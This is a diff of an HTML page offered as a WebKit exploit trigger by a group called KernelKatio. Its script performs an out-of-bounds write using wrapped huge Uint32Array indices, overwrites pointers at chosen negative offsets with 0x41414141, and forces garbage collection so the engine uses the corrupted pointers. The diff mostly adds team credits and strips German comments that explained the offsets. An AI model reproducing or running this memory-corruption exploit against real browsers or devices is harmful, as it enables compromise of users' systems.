@@ -3,18 +3,46 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v8.0 (Targeted)</title>
+    <title>KernelKatio WebKit Exploit v8.1 (Team Edition)</title>
     <style>
-        body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
+        body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
-        #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; }
+        #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; flex-grow: 1; }
         .highlight { color: #f00; font-weight: bold; }
+        
+        /* Das ist der Bereich für das Team-Credit */
+        #credits {
+            margin-top: 20px;
+            text-align: center;
+            color: #888;
+            font-size: 14px;
+            border-top: 1px dashed #333;
+            padding-top: 10px;
+            padding-bottom: 20px;
+        }
+        #credits span {
+            color: #f0f;
+            font-weight: bold;
+        }
     </style>
+    <!-- 
+        ==================================================
+        SPECIAL THANKS TO:
+        - Dr. Senior (For the Kernel/Offset research)
+        - BreadJS (For the incredible Heap Walk tool)
+        - The whole KernelKatio Team
+        ================================================== 
+    -->
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v8.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v8.1</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
+
+    <!-- Der sichtbare Credit-Bereich unten -->
+    <div id="credits">
+        ❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️
+    </div>
 
     <script>
         const logBox = document.getElementById("log");
@@ -32,12 +60,15 @@
         }
 
         function init() {
+            // Loggt die Credits direkt in die Konsole
+            console.log("%c🚀 CREDITS: KernelKatio, Dr. Senior, BreadJS 🚀", "color: #f0f; font-size: 16px; font-weight: bold;");
+            
             const urlParams = new URLSearchParams(window.location.search);
             const sizeParam = urlParams.get('size');
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- TARGETED OVERWRITE v8.0 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- TARGETED OVERWRITE v8.1 (Size: ${TARGET_SIZE}) ---`);
 
             try {
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
@@ -45,12 +76,6 @@
                 
                 uiLog("Phase 1: Allocating and preparing targets...");
 
-                // Die Offsets, die wir im Dump gefunden haben (in Bytes)
-                // Umgerechnet in Uint32Array-Elemente (Offset / 4)
-                // -4 bytes = Element 1
-                // -20 bytes = Element 5
-                // -32 bytes = Element 8
-                // -72 bytes = Element 18
                 let targetElements = [1, 5, 8, 18];
 
                 uiLog("Phase 2: Overwriting specific pointers with 0x41414141...");
@@ -59,10 +84,9 @@
                     let elemOffset = targetElements[i];
                     let hugeIndex = 0xFFFFFFFF - (elemOffset - 1);
                     
-                    uiLog(`Targeting offset -${elemOffset * 4} bytes (Element ${elemOffset})...`);
+                    uiLog(`Targeting offset -${elemOffset * 4} bytes...`);
                     
                     try {
-                        // Wir überschreiben den Pointer an dieser exakten Stelle
                         vulnView32[hugeIndex] = 0x41414141; 
                         uiLog(`Successfully wrote to -${elemOffset * 4} bytes.`);
                     } catch (e) {
@@ -72,7 +96,6 @@
 
                 uiLog("Phase 3: Write complete. Triggering garbage collection...", true);
                 
-                // Erzwinge eine Garbage Collection, damit die Engine die korrupten Pointer benutzt
                 for (let i = 0; i < 5; i++) {
                     let temp = new ArrayBuffer(1024 * 1024);
                 }
